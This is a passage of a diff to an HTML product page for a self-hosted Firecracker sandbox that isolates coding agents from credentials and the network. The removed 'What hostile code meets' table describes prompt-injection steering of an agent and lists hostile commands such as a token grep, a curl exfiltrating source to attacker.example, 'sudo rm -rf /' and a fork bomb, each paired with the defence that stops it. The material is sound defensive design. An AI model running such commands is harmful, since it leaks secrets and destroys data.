17l29.4 -17M303 207v34M197 234.2l29.4 17v34l-29.4 17l-29.4 -17v-34zM167.6 251.2l29.4 17l29.4 -17M197 268.2v34M409 173l29.4 17v34l-29.4 17l-29.4 -17v-34zM379.6 190l29.4 17l29.4 -17M409 207v34M303 234.2l29.4 17v34l-29.4 17l-29.4 -17v-34zM273.6 251.2l29.4 17l29.4 -17M303 268.2v34M250 264.8l29.4 17v34l-29.4 17l-29.4 -17v-34zM220.6 281.8l29.4 17l29.4 -17M250 298.8v34"/><path opacity=".22" stroke-dasharray="3 4" d="M144 81.2l29.4 17v34l-29.4 17l-29.4 -17v-34zM114.6 98.2l29.4 17l29.4 -17M144 115.2v34M250 81.2l29.4 17v34l-29.4 17l-29.4 -17v-34zM220.6 98.2l29.4 17l29.4 -17M250 115.2v34M250 203.6l29.4 17v34l-29.4 17l-29.4 -17v-34zM220.6 220.6l29.4 17l29.4 -17M250 237.6v34M356 203.6l29.4 17v34l-29.4 17l-29.4 -17v-34zM326.6 220.6l29.4 17l29.4 -17M356 237.6v34"/></svg>
+    <div class="top">
+      <p class="what">Sandboxes for coding agents, on a host you run. Built on Firecracker.</p>
+      <nav aria-label="Main"><a href="#why">Why</a><a href="#run">Run it</a><a href="#proven">Status</a><a href="./channels.html">Docs</a><a href="./security.html">Security</a></nav>
+    </div>
+    <h1 class="mark pair" aria-label="hostside, alpha"><span class="host">host</span><span class="side">side<span class="alpha">alpha</span></span></h1>
+    <div class="window" aria-hidden="true">
+      <div class="pair">
+        <div class="col"><span class="ghost">host</span><ul><li>keys</li><li>rules</li><li>quotas</li><li>connectors</li><li>grants</li><li>hostnames</li><li>records</li><li>killswitch</li></ul></div>
+        <div class="col"><span class="ghost">side</span><ul><li>run code</li><li><code>sudo</code></li><li>clone a repo</li><li><code class="long"><span class="wide">npm install questionable-legacy-dependencies</span><span class="narrow">npm i questionable-deps</span></code></li><li>run tests</li><li>push a branch</li><li>open a PR</li><li>call a model</li><li>use tools</li><li>break things</li></ul></div>
+      </div>
+    </div>
+    <div class="lead beat seen pair">
+      <div class="txt hostv">
+        <h2><span>Holds the keys.</span> <span>Makes the rules.</span></h2>
+        <p>Everything worth stealing stays on this side. By default the VM holds <b>no credential at all</b>.</p>
+      </div>
+      <div class="txt sidev">
+        <h2><span>MicroVMs run the code.</span> <span>And hold nothing.</span></h2>
+        <p>One <b>Firecracker microVM</b> per task: root, a disk, a toolchain. <b>No NIC. No keys</b>, unless you put one there.</p>
+      </div>
+    </div>
+  </header>
+
+  <div class="story">
+    <section class="beat pair drive">
+      <div class="txt hostv">
+        <h2>You <b>drive</b> it.</h2>
+        <p><code>POST /v1/sandboxes</code>, then commands and files over <b>a Unix socket</b>. The VM <b>can't call back</b>.</p>
+      </div>
+      <div class="eg"><div class="box hollow flip">
+        <b>In the VM</b>
+        <div class="exs">
+          <div class="ex on"><span class="mono k">POST …/commands</span><span class="mono m">cargo test</span><span class="d">Runs in its own kernel. Root with <span class="mono">"sudo": true</span>. Output streams back.</span></div>
+          <div class="ex"><span class="mono k">POST …/commands</span><span class="mono m">"detach": true</span><span class="d">Runs on after you hang up. Wait on it, read its logs or kill it, by id.</span></div>
+          <div class="ex"><span class="mono k">PUT …/files</span><span class="mono m">a tar.gz body</span><span class="d">Files in. <span class="mono">GET …/files?path=</span> reads one back out.</span></div>
+          <div class="ex"><span class="mono k">POST …/stream?port=8080</span><span class="mono m">Upgrade: sb-stream</span><span class="d">A raw two-way byte stream to a port or a Unix socket in the VM.</span></div>
+          <div class="ex"><span class="mono k">POST …/stop</span><span class="mono m">POST …/resume</span><span class="d">A persistent sandbox keeps its workspace between sessions.</span></div>
+        </div>
+      </div></div>
+      <i class="lane"><em class="a">your tooling</em><em class="b">vsock 2500</em></i>
+    </section>
+
+    <section class="beat pair fetch">
+      <div class="eg"><div class="box flip">
+        <b>Fetch proxy</b>
+        <div class="exs">
+          <div class="ex on" data-a="registry.npmjs.org"><span class="mono m">deps-npm</span><span class="mono">registry.npmjs.org</span><span class="d">Enough for <span class="mono">npm ci</span>.</span></div>
+          <div class="ex" data-a="static.crates.io"><span class="mono m">deps-rust</span><span class="mono">index.crates.io, static.crates.io</span><span class="d">Enough for <span class="mono">cargo build</span>.</span></div>
+          <div class="ex" data-a="files.pythonhosted.org"><span class="mono m">deps-py</span><span class="mono">pypi.org, files.pythonhosted.org</span><span class="d">Enough for <span class="mono">pip install</span>.</span></div>
+          <div class="ex" data-a="github.com"><span class="mono m">github</span><span class="mono">github.com</span><span class="d">Enough for <span class="mono">git clone --depth 1</span>.</span></div>
+          <div class="ex" data-a=""><span class="mono m">deny-all</span><span class="mono">no hostnames</span><span class="d">The default. Any name gets <span class="mono">403 Forbidden</span>.</span></div>
+        </div>
+      </div><span>Example lists. You write your own. The proxy reads the hostname, never the TLS.</span></div>
+      <div class="txt sidev">
+        <h2>It can <b>fetch</b>.</h2>
+        <p>TLS to hostnames on <b>a list you wrote</b>. <b>Default list: none.</b> An open list closes after <b>15 min</b> unless you set another time.</p>
+      </div>
+      <i class="lane"><em class="a">registry.npmjs.org</em><em class="b">vsock 1080</em></i>
+    </section>
+
+    <section class="beat pair ask">
+      <div class="eg"><div class="box flip">
+        <b>Gateway</b>
+        <div class="exs">
+          <div class="ex on"><span class="mono m">git.push</span><span class="mono">git push origin HEAD:bot/fix-123</span><span class="d">Repository and branch prefix, checked ref by ref.</span><span class="st full">Checked against real GitHub</span></div>
+          <div class="ex"><span class="mono m">git.fetch</span><span class="mono">git clone cap::github/example-org/example-repo</span><span class="d">A token for that one repository. None in the VM.</span><span class="st full">Checked against real GitHub</span></div>
+          <div class="ex"><span class="mono m">github.pr</span><span class="mono">POST /call/github.pr/repos/o/r/pulls</span><span class="d">The head must be a branch the grant allows. No merge.</span><span class="st half">Against a stand-in</span></div>
+          <div class="ex"><span class="mono m">model.messages</span><span class="mono">ANTHROPIC_BASE_URL=…/call/model.messages</span><span class="d">The host attaches the key. The VM holds a dummy.</span><span class="st half">Against a stand-in</span></div>
+          <div class="ex"><span class="mono m">tools.mcp</span><span class="mono">"url": "…/call/tools.mcp/mcp"</span><span class="d">An MCP server you configured, called by the host.</span><span class="st half">Against a stand-in</span></div>
+          <div class="ex"><span class="mono m">notes.read</span><span class="mono">curl … http://cap/call/notes.read/notes/today</span><span class="d">Your own tool: an HTTP server on a Unix socket, a menu entry and a grant.</span><span class="st">Yours to add</span></div>
+        </div>
+      </div><span>Each is a named operation with its own checks and ceilings.</span></div>
+      <div class="txt sidev">
+        <h2>It can <b>ask</b>.</h2>
+        <p><code>git push origin HEAD:bot/fix-123</code>. The gateway checks <b>repo, branch and quota</b>, then makes the call <b>itself</b>. The key stays put.</p>
+      </div>
+      <i class="lane"><em class="b">vsock 1081</em></i>
+    </section>
+
+    <section class="beat pair no">
+      <div class="txt hostv">
+        <h2>What you didn't grant <b>stops on the host</b>.</h2>
+        <p>The gateway refuses it <b>before any token exists</b>. Nothing leaves.</p>
+      </div>
+      <div class="eg"><span class="mono">$ git push origin HEAD:main</span><span class="mono" style="color: var(--no); font-weight: 700">403 scope</span></div>
+      <i class="lane"></i>
+    </section>
+  </div>
 </div>
 
-<section>
-  <div class="wrap">
-    <h2>One machine per agent, three ways out</h2>
-    <figure class="figure" style="margin-top: 18px">
-      <svg viewBox="0 0 1000 400" role="img" aria-labelledby="arch-title arch-desc">
-        <title id="arch-title">How a sandbox reaches the outside</title>
-        <desc id="arch-desc">Your tooling calls the broker, which controls a microVM. The microVM reaches the internet only through a proxy that allows listed hostnames, and reaches GitHub or another API only through a capability gateway that holds the credentials.</desc>
-        <defs>
-          <marker id="ah-control" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" class="f-control"/></marker>
-          <marker id="ah-egress" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" class="f-egress"/></marker>
-          <marker id="ah-cap" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" class="f-cap"/></marker>
-        </defs>
+<section class="sec" aria-labelledby="h-lanes">
+  <h2 id="h-lanes">Three ways through the wall</h2>
+  <p>Each is a process on the host that checks, limits and records. Switch the hostname list, pick a tool, pull the killswitch.</p>
+      <div class="lz-wrap">
+      <div class="lz" id="lz">
+        <div class="c o hd r1">Outside</div><div class="c h hd r1">On the host</div><div class="w r1"></div><div class="c v hd r1">In the VM</div>
 
-        <rect class="d-host" x="200" y="24" width="604" height="352" rx="14"/>
-        <text class="d-label" x="218" y="48">ONE LINUX HOST, YOURS</text>
+        <div class="c h r2 drive"><div class="card">
+          <h3>Control API</h3>
+          <ul><li>POST /v1/sandboxes</li><li>POST …/commands <span>cargo test</span></li><li>PUT …/files <span>tar.gz in</span></li><li>PUT …/profile <span>deny-all</span></li></ul>
+          <p>HTTP on a Unix socket: curl, CI, your runner. The caller's uid is its identity. No token, no TCP.</p>
+        </div></div>
+        <div class="w gap r2"></div>
+        <i class="ln inward r2 drive"></i>
+        <div class="c v r2 drive"><span class="port">drive<small>vsock 2500</small></span>
+          <div class="node arr-r"><span class="t">cargo test</span><span>Runs in its own kernel. It answers. It can't start a call.</span></div></div>
 
-        <!-- your tooling -->
-        <rect class="d-box" x="14" y="160" width="152" height="80" rx="8"/>
-        <text class="d-t" x="90" y="194" text-anchor="middle">Your tooling</text>
-        <text class="d-s" x="90" y="214" text-anchor="middle">the agent loop,</text>
-        <text class="d-s" x="90" y="229" text-anchor="middle">whatever calls the model</text>
+        <div class="c o r3 fetch"><div class="node arr-l"><span class="t">registry.npmjs.org</span><span>TLS end to end.</span></div></div>
+        <i class="ln away r3 fetch"></i>
+        <div class="c h r3 fetch"><div class="card">
+          <h3>Hostname lists <span class="bad rv">revoked</span></h3>
+          <div class="lists" role="radiogroup" aria-label="Hostname list for this sandbox">
+            <label><input type="radio" name="lz-list" value="deny-all" id="lz-l0"><span class="n">deny-all</span><span class="a">nothing, DNS included</span></label>
+            <label><input type="radio" name="lz-list" value="deps-npm" id="lz-l1" checked><span class="n">deps-npm</span><span class="a">registry.npmjs.org</span><span class="clk" aria-hidden="true">15:00</span></label>
+            <label><input type="radio" name="lz-list" value="github" id="lz-l2"><span class="n">github</span><span class="a">github.com</span><span class="clk" aria-hidden="true">15:00</span></label>
+            <label><input type="radio" name="lz-list" value="deps-rust" id="lz-l3"><span class="n">deps-rust</span><span class="a">index.crates.io, static.crates.io</span><span class="clk" aria-hidden="true">15:00</span></label>
+          </div>
+          <p id="lz-fetch-v" aria-live="polite">registry.npmjs.org is on this list. Tunnel opened, TLS unread.</p>
+          <p>You write the lists. A client switches by name, by default only to a narrower one. An open list goes back to deny-all after 15 min unless you set another time. Port 443 only. The proxy reads the name, never the TLS.</p>
+        </div></div>
+        <div class="w gap r3"></div>
+        <i class="ln inward r3 fetch"></i>
+        <div class="c v r3 fetch"><span class="port">fetch<small>vsock 1080</small></span>
+          <div class="node"><span class="t">npm install</span><span class="sees" id="lz-fetch-sees">sees: packages install</span></div></div>
 
-        <!-- 1 control -->
-        <line class="d-line l-control" x1="166" y1="200" x2="222" y2="200" marker-end="url(#ah-control)"/>
-        <rect class="d-control" x="224" y="165" width="136" height="70" rx="8"/>
-        <text class="d-t" x="292" y="196" text-anchor="middle">broker</text>
-        <text class="d-s" x="292" y="215" text-anchor="middle">an HTTP API, /v1</text>
-        <text class="d-m" x="292" y="256" text-anchor="middle">create · run · read</text>
-        <line class="d-line l-control" x1="360" y1="200" x2="408" y2="200" marker-end="url(#ah-control)"/>
-        <circle class="f-control" cx="224" cy="165" r="11"/><text class="d-num" x="224" y="169" text-anchor="middle">1</text>
-
-        <!-- the guest -->
-        <rect class="d-guest" x="410" y="66" width="184" height="278" rx="12"/>
-        <text class="d-t" x="502" y="98" text-anchor="middle">microVM</text>
-        <text class="d-s" x="502" y="116" text-anchor="middle">one per sandbox</text>
-        <rect class="d-box" x="430" y="136" width="144" height="34" rx="6"/>
-        <text class="d-s" x="502" y="158" text-anchor="middle">the code the agent runs</text>
-        <rect class="d-box" x="430" y="180" width="144" height="34" rx="6"/>
-        <text class="d-s" x="502" y="202" text-anchor="middle">a disk of its own</text>
-        <rect class="d-box" x="430" y="224" width="144" height="34" rx="6"/>
-        <text class="d-s" x="502" y="246" text-anchor="middle">git, Node, Python, Rust</text>
-        <text class="d-no" x="502" y="292" text-anchor="middle">no network card</text>
-        <text class="d-no" x="502" y="312" text-anchor="middle">no credentials</text>
-
-        <!-- 2 network -->
-        <line class="d-line l-egress" x1="594" y1="127" x2="640" y2="127" marker-end="url(#ah-egress)"/>
-        <rect class="d-egress" x="642" y="92" width="144" height="70" rx="8"/>
-        <text class="d-t" x="714" y="123" text-anchor="middle">proxy</text>
-        <text class="d-s" x="714" y="142" text-anchor="middle">the hostnames you list</text>
-        <text class="d-m" x="714" y="183" text-anchor="middle">default: none</text>
-        <line class="d-line l-egress" x1="786" y1="127" x2="834" y2="127" marker-end="url(#ah-egress)"/>
-        <circle class="f-egress" cx="642" cy="92" r="11"/><text class="d-num" x="642" y="96" text-anchor="middle">2</text>
-        <rect class="d-box" x="836" y="92" width="150" height="70" rx="8"/>
-        <text class="d-t" x="911" y="123" text-anchor="middle">the internet</text>
-        <text class="d-m" x="911" y="142" text-anchor="middle">registry.npmjs.org</text>
-
-        <!-- 3 capabilities -->
-        <line class="d-line l-cap" x1="594" y1="283" x2="640" y2="283" marker-end="url(#ah-cap)"/>
-        <rect class="d-cap" x="642" y="248" width="144" height="70" rx="8"/>
-        <text class="d-t" x="714" y="279" text-anchor="middle">capability gateway</text>
-        <text class="d-s" x="714" y="298" text-anchor="middle">holds the keys</text>
-        <text class="d-m" x="714" y="339" text-anchor="middle">checked · counted · recorded</text>
-        <line class="d-line l-cap" x1="786" y1="283" x2="834" y2="283" marker-end="url(#ah-cap)"/>
-        <circle class="f-cap" cx="642" cy="248" r="11"/><text class="d-num" x="642" y="252" text-anchor="middle">3</text>
-        <rect class="d-box" x="836" y="248" width="150" height="70" rx="8"/>
-        <text class="d-t" x="911" y="279" text-anchor="middle">GitHub, an API</text>
-        <text class="d-s" x="911" y="298" text-anchor="middle">sees the host's token</text>
-      </svg>
-      <figcaption>Everything inside the dashed line is this repository, running on your machine. The guest is a Firecracker microVM; its only links to the host are virtual sockets that these three processes answer.</figcaption>
-    </figure>
-
-    <div class="ways">
-      <div class="way control">
-        <span class="n">1 · control</span>
-        <h3>Your tooling reaches in</h3>
-        <p><span class="lbl">WHAT LEAVES</span> Command output and files, to the tooling that asked for them and nowhere else.</p>
-        <p><span class="lbl">GUARDED BY</span> A socket per agent. The sandbox cannot start a call; it only answers.</p>
-        <p class="go"><a href="#control">The controls on it ↓</a></p>
-      </div>
-      <div class="way egress">
-        <span class="n">2 · network</span>
-        <h3>Internet by hostname</h3>
-        <p><span class="lbl">WHAT LEAVES</span> Anything the code can read, but only to a hostname on the sandbox's list.</p>
-        <p><span class="lbl">GUARDED BY</span> A proxy on the host. The list is empty by default and you can cut it at any time.</p>
-        <p class="go"><a href="#network">The controls on it ↓</a></p>
-      </div>
-      <div class="way cap">
-        <span class="n">3 · capabilities</span>
-        <h3>The host acts for it</h3>
-        <p><span class="lbl">WHAT LEAVES</span> What a named operation carries: a push to a branch under <code>bot/</code>, one API request.</p>
-        <p><span class="lbl">GUARDED BY</span> A menu, a grant and limits. The credential never enters the sandbox.</p>
-        <p class="go"><a href="#capabilities">The controls on it ↓</a></p>
-      </div>
-    </div>
-  </div>
-</section>
-
-<section>
-  <div class="wrap">
-    <h2>Why build it this way</h2>
-    <div class="narrow">
-      <p>An agent that runs code runs what its model was talked into running. A README, a web page, an issue comment or a dependency's install script can each steer it, and you wrote none of them. So the question that matters is what that code can reach, and where what it reads can go.</p>
-    </div>
-    <div class="versus">
-      <div>
-        <span class="tag bad">the usual way</span>
-        <h3>Put the credential in the sandbox</h3>
-        <p>A token in an environment variable, and open internet. The agent can work. So can anything that steers it: the token is a file read and one request away from leaving, and it works from anywhere until someone revokes it.</p>
-      </div>
-      <div>
-        <span class="tag good">this way</span>
-        <h3>Keep the credential on the host</h3>
-        <p>The sandbox holds nothing and can dial nothing. It asks the host for one named thing. The host checks the request against what you allowed, does it with a key the sandbox never sees, and keeps a record.</p>
-      </div>
-    </div>
-  </div>
-</section>
-
-<section class="mech" id="control">
-  <div class="wrap">
-    <h2><span class="num control">1</span> Control <span class="dir">your tooling → sandbox</span></h2>
-    <div class="mech-grid">
-      <div>
-        <p>The broker serves a small HTTP API. Your tooling uses it to create a sandbox, run commands in it, put files in and read results out. It is the only one of the three that the sandbox cannot start: every call begins on the host.</p>
-        <div class="box">
-          <span class="k">WHAT CAN LEAVE THIS WAY</span>
-          A command's output, a file your tooling reads out, and bytes from a server running in the sandbox. All of it goes to one place: the caller on that agent's own socket.
-        </div>
-        <div class="box open">
-          <span class="k">WHAT IT LEAVES OPEN</span>
-          What comes out was written by untrusted code, and it goes to your tooling and then to your model. The broker does not read or clean it. <strong>How output is wrapped before a model sees it is your tooling's job.</strong>
-        </div>
-      </div>
-      <div>
-        <span class="controls-k">THE CONTROLS ON IT</span>
-        <ul class="controls">
-          <li><strong>Started from outside</strong><span>The sandbox has no way to call this API. It is asked, and it answers.</span></li>
-          <li><strong>The socket is the identity</strong><span>Each agent has a Unix socket of its own, and the kernel says which user connected. There is no API key to leak.</span></li>
-          <li><strong>One agent, its own sandboxes</strong><span>Another agent's sandbox answers <code>404</code>, the same as one that does not exist.</span></li>
-          <li><strong>Nothing passed on raw</strong><span>Everything the sandbox sends back is parsed and rewritten into the API's own shapes before a client sees it.</span></li>
-          <li><strong>Bounded reads</strong><span>Command output is capped (16 MiB by default, and the command is killed there). A file read is one regular file of 64 MiB at most; a symlink is never followed.</span></li>
-          <li><strong>Checked on the way in</strong><span>By default, an upload, an argument or an environment variable shaped like a well-known credential is refused, so a token is not placed in a sandbox by mistake. An operator can exempt named environment variables of a command, per agent.</span></li>
-          <li><strong>Recorded, not read</strong><span>Each command's arguments and each file moved go to a private audit. Output is streamed to the caller; the broker neither stores it nor logs it.</span></li>
-        </ul>
-      </div>
-    </div>
-    <details class="more">
-      <summary>Show the calls</summary>
-      <div class="inner">
-<pre>SOCK=/run/sandbox-broker/mybot/api.sock
-b() { curl -s --unix-socket "$SOCK" "$@"; }
-
-b -X POST http://broker/v1/sandboxes -d '{"profile": "deps-npm"}'
-<span class="o">{"name": "sw-mybot-1", "status": "running", …}</span>
-
-b -X POST http://broker/v1/sandboxes/sw-mybot-1/commands \
-  -d '{"command": "npm", "args": ["test"]}'
-<span class="o">{"stream": "stdout", "data": "…"}
-{"exit_code": 0, "duration_ms": 48213}</span>
-
-b 'http://broker/v1/sandboxes/sw-mybot-1/files?path=report.json'</pre>
-        <p class="cap-note">More: <a href="./channels.html#control">every call, detached commands, streams into the sandbox, lifetimes and budgets</a>.</p>
-      </div>
-    </details>
-  </div>
-</section>
-
-<section class="mech" id="network">
-  <div class="wrap">
-    <h2><span class="num egress">2</span> Network <span class="dir">sandbox → internet</span></h2>
-    <div class="mech-grid">
-      <div>
-        <p>The guest has no network device. Programs in it use ordinary proxy settings, which lead over a virtual socket to a proxy process on the host: one per sandbox, holding that sandbox's list of hostnames. Whether a connection is made is decided there.</p>
-        <div class="box">
-          <span class="k">WHAT CAN LEAVE THIS WAY</span>
-          Anything the code can read, to any hostname on the sandbox's current list, as an encrypted stream that the proxy carries and does not look into.
-        </div>
-        <div class="box open">
-          <span class="k">WHAT IT LEAVES OPEN</span>
-          <strong>An allowed hostname is a way out.</strong> Whatever can reach it can send data to it. There is no bandwidth limit either: bytes are counted, not throttled. So the pattern is to fetch under a list, cut to nothing, and only then run the untrusted part.
-        </div>
-      </div>
-      <div>
-        <span class="controls-k">THE CONTROLS ON IT</span>
-        <ul class="controls">
-          <li><strong>Off by default</strong><span>The profile <code>deny-all</code> allows no name at all, DNS included.</span></li>
-          <li><strong>By hostname, on the host</strong><span>A profile is a list of names you write per agent. The sandbox cannot resolve or dial anything itself.</span></li>
-          <li><strong>Public addresses only</strong><span>Every address a name resolves to is checked. One that points at your LAN or the host is refused, even when the name is on the list.</span></li>
-          <li><strong>Port 443 only</strong><span>Plain HTTP is not carried.</span></li>
-          <li><strong>Tightening cuts</strong><span>When a sandbox's profile is narrowed, connections the new list forbids are closed at once.</span></li>
-          <li><strong>No quiet widening</strong><span>Per agent, a running sandbox's list may only shrink, or may switch among that agent's named profiles. It never becomes every name.</span></li>
-          <li><strong>Not left open</strong><span>A sandbox off <code>deny-all</code> for 15 minutes (or the limit its profile sets) is switched back, with a notice five minutes before.</span></li>
-          <li><strong>Counted</strong><span>Bytes in and out per session, and which names were asked for and refused, go to the private audit. Contents never do.</span></li>
-        </ul>
-      </div>
-    </div>
-    <details class="more">
-      <summary>Show the config and the calls</summary>
-      <div class="inner">
-        <div class="pair">
-<pre><span class="c"># the broker's config: this agent's profiles</span>
-[agents.mybot]
-switch = "tighten-only"
-profiles.deps-npm = { allow = ["registry.npmjs.org"] }
-profiles.deps-py  = { allow = ["pypi.org", "files.pythonhosted.org"] }</pre>
-<pre><span class="c"># fetch, tighten, run</span>
-b -X POST http://broker/v1/sandboxes -d '{"profile": "deps-npm"}'
-<span class="c"># … npm ci …</span>
-b -X PUT http://broker/v1/sandboxes/sw-mybot-1/profile \
-  -d '{"profile": "deny-all"}'
-<span class="c"># … now run what the model wrote …</span></pre>
-        </div>
-        <p class="cap-note">More: <a href="./channels.html#network">profiles and what the proxy enforces</a>.</p>
-      </div>
-    </details>
-  </div>
-</section>
-
-<section class="mech" id="capabilities">
-  <div class="wrap">
-    <h2><span class="num cap">3</span> Capabilities <span class="dir">sandbox → host → a tool or an API</span></h2>
-    <div class="mech-grid">
-      <div>
-        <p>Some work needs a credential: cloning a private repository, pushing a branch, calling an API. A capability is one such operation, named on a menu you write. The code in the sandbox asks for it over a local socket, and a gateway on the host carries it out with a credential that stays on the host.</p>
-        <div class="box">
-          <span class="k">WHAT CAN LEAVE THIS WAY</span>
-          What the operation carries: a request to a tool of yours, the commits of a push to a branch the policy allows, the text of a pull request.
-        </div>
-        <div class="box open">
-          <span class="k">WHAT IT LEAVES OPEN</span>
-          The gateway judges the shape of a request, not its meaning. <strong>It does not read an API request's body or a push's commits</strong>, so free text can carry data out, and a pushed branch is code wherever your CI runs it. Everything in one sandbox shares that sandbox's grants.
-        </div>
-      </div>
-      <div>
-        <span class="controls-k">THE CONTROLS ON IT</span>
-        <ul class="controls">
-          <li><strong>Identity from the kernel</strong><span>Each sandbox's calls arrive as a user of its own. A caller cannot claim to be another, and headers that try are stripped.</span></li>
-          <li><strong>A menu and a grant</strong><span>Only operations you listed exist, only for the agents you granted them to, and only for the repositories the grant names.</span></li>
-          <li><strong>The shape is checked</strong><span>Method, path (segment for segment against a template), query keys and headers are each matched against the menu entry. Anything else is refused.</span></li>
-          <li><strong>The key stays on the host</strong><span>The gateway attaches the credential. For GitHub it mints a token per call, for one repository, with the permissions the entry lists.</span></li>
-          <li><strong>A push is read first</strong><span>Every branch a push would change is checked: a required prefix, protected branches, no deletes or moves unless allowed. One bad ref refuses the whole push.</span></li>
-          <li><strong>Refused before sent</strong><span>A refusal happens on the host. Nothing reaches the far end and no token is minted for it.</span></li>
-          <li><strong>Limits on every entry</strong><span>In flight, per minute and per day, plus request and response sizes.</span></li>
-          <li><strong>Revocation cuts</strong><span>Taking a grant away ends the calls using it, mid-stream.</span></li>
-          <li><strong>Every call recorded</strong><span>Who, which capability, the path, granted or why refused, and the sizes. Never a body.</span></li>
-        </ul>
-      </div>
-    </div>
-    <details class="more">
-      <summary>Show the config and the calls</summary>
-      <div class="inner">
-        <div class="pair">
-<pre><span class="c"># the gateway's menu (abridged)</span>
-[capabilities."git.push"]
-kind = "git_push"
-upstream = "github"    <span class="c"># a GitHub App; its key stays here</span>
-permissions = { contents = "write" }
-branch_prefix = "bot/"
-ceiling = { per_day = 100, per_minute = 10, concurrent = 2, … }
-
-<span class="c"># the broker's config: who holds it, and for what</span>
-[agents.mybot.grants."git.push"]
-scope = { repos = ["acme/web"] }</pre>
-<pre><span class="c"># in the sandbox: no token anywhere</span>
-git clone cap::github/acme/web
-git push origin HEAD:bot/fix-123
-
-git push origin HEAD:main
-<span class="c"># ^ refused on the host: 403, scope</span>
-
-curl --unix-socket "$SB_CAP_SOCK" \
-  http://cap/call/github.pr/repos/acme/web/pulls \
-  -H 'content-type: application/json' \
-  -d '{"title": "Fix 123", "head": "bot/fix-123", "base": "main"}'</pre>
-        </div>
-        <p class="cap-note">More: <a href="./capabilities.html">the four kinds of capability, writing a menu, grants, and adding a tool of your own</a>.</p>
-      </div>
-    </details>
-  </div>
-</section>
-
-<section>
-  <div class="wrap">
-    <h2>What hostile code meets</h2>
-    <p class="sub">Suppose a comment in an issue talks the model into trying something else. This is what each attempt runs into.</p>
-    <div class="table-scroll">
-    <table class="table">
-      <thead><tr><th>the code in the sandbox tries</th><th>what happens</th></tr></thead>
-      <tbody>
-        <tr>
-          <td><code>env | grep -i token</code>, reading every file on the disk</td>
-          <td><strong>There is nothing to find.</strong> By default no credential is put in the guest (an operator may name one environment variable to pass on a command), and the token the gateway uses never leaves the host.</td>
-        </tr>
-        <tr>
-          <td><code>curl https://attacker.example -d @src.tar</code></td>
-          <td><strong>No route.</strong> The guest has no network device. Under <code>deny-all</code> the proxy answers no name at all; under a list, only the names on it.</td>
-        </tr>
-        <tr>
-          <td><code>git push origin HEAD:main</code></td>
-          <td><strong>Refused on the host</strong> (<code>403</code>, <code>scope</code>). The push names a branch outside <code>bot/</code>, so no token is minted and no byte of it reaches GitHub.</td>
-        </tr>
-        <tr>
-          <td><code>git clone cap::github/acme/payroll</code></td>
-          <td><strong>Refused the same way.</strong> The grant names <code>acme/web</code>. A token is only ever minted for one repository that the grant reaches.</td>
-        </tr>
-        <tr>
-          <td>Opening pull requests in a loop</td>
-          <td><strong><code>429</code></strong> once the capability's limit for the minute or the day is spent.</td>
-        </tr>
-        <tr>
-          <td><code>sudo rm -rf /</code>, a fork bomb, filling the disk</td>
-          <td><strong>It breaks its own machine.</strong> Root in the guest is expected and is not root on the host. CPUs, memory, disk and lifetime are fixed from outside; delete the sandbox and make another.</td>
-        </tr>
-        <tr>
-          <td>Anything, after you have noticed</td>
-          <td><strong>Revoke the sandbox.</strong> Its network goes to nothing and its grants are taken away. Connections and calls in flight are cut, and that sandbox can never be widened again.</td>
-        </tr>
-      </tbody>
-    </table>
-    </div>
-  </div>
-</section>
-
-<section>
-  <div class="wrap">
-    <h2>The rest of it, briefly</h2>
-    <div class="grid">
-      <div>
-        <h3>A real machine, quickly</h3>
-        <p>A Firecracker microVM per sandbox, booted in about two seconds: Ubuntu 24.04 with git, Node, Python and Rust. The agent can be root, install packages and run servers.</p>
-      </div>
-      <div>
-        <h3>Workspaces that last</h3>
-        <p>Stop a sandbox and resume it later on the same disk. Start a new one from a copy of another's. Idle, expired and orphaned sandboxes are swept up for you.</p>
-      </div>
-      <div>
-        <h3>Budgets, and no model inside</h3>
-        <p>CPU budgets per day and month and caps on running sandboxes. It is plain HTTP and JSON over a Unix socket, for any language, any model and any agent framework.</p>
-      </div>
-    </div>
-
-    <ul class="plain">
-      <li><strong>It is one host.</strong> No cluster and no scheduler. The API is a Unix socket, so your tooling runs on the same machine. It needs Linux with KVM.</li>
-      <li><strong>One sandbox is one level of trust.</strong> There are no walls inside a sandbox. Code that must not spend a grant, or see a file, belongs in a different sandbox.</li>
-    </ul>
-
-    <div class="status">
-      <p><strong>Where it stands, December 2026.</strong> Sandboxes, the control API and the network proxy are deployed on the author's host. The capability gateway is tested end to end from a real guest under Firecracker, against a stand-in for GitHub, and runs on the same host. It was run against GitHub itself on 4 December 2026, for one private scratch repository: clone, push, a pull request, every refusal and a live revoke, with no token found anywhere afterwards. No agent yet holds a grant for a repository that matters.</p>
-    </div>
-
-    <details class="more">
-      <summary>A whole task, end to end: fix a bug and open a pull request</summary>
-      <div class="inner">
-        <p>An agent called <code>mybot</code> works on the private repository <code>acme/web</code>, with the menu and the grant shown above. At no point is there a GitHub token inside the sandbox.</p>
-        <ol class="steps">
-          <li>
-            <div>
-              <h3>Create a sandbox</h3>
-              <p>With the npm registry reachable and three grants. The call returns once the guest has booted.</p>
-              <span class="where control">1 · control</span>
+        <div class="c o r4 ask"><div class="node arr-l"><span class="t" id="lz-ask-out">GitHub</span><span id="lz-ask-leaves">The host's own call, with a token it mints: one repo, an hour at most.</span></div></div>
+        <i class="ln away r4 ask"></i>
+        <div class="c h r4 ask"><div class="card arr-l">
+          <h3>Gateway <span class="mono">sb-cap</span> <span class="bad rv">revoked</span></h3>
+          <div class="chk" id="lz-chk" aria-live="polite"><span>who ✓</span><span>grant ✓</span><span>scope ✓</span><span>rate ✓</span><span>body ✓</span><span>quota ✓</span></div>
+          <p>Checked in that order. A refused call touches no network and mints no token.</p>
+          <div class="keyline"><i></i><span><b>The key</b> stays in <span class="mono">/etc/sb-cap/keys/</span>. It sits on no line. Nothing key-shaped crosses the wall.</span></div>
+        </div></div>
+        <div class="w gap r4"></div>
+        <i class="ln inward r4 ask"></i>
+        <div class="c v r4 ask"><span class="port">ask<small>vsock 1081</small></span>
+          <div class="node">
+            <div class="pick" id="lz-pick" role="group" aria-label="Example gateway call">
+              <button type="button" data-k="push" aria-pressed="true">git push, bot/ branch</button>
+              <button type="button" data-k="main" aria-pressed="false">git push, main</button>
+              <button type="button" data-k="pr" aria-pressed="false">open a PR</button>
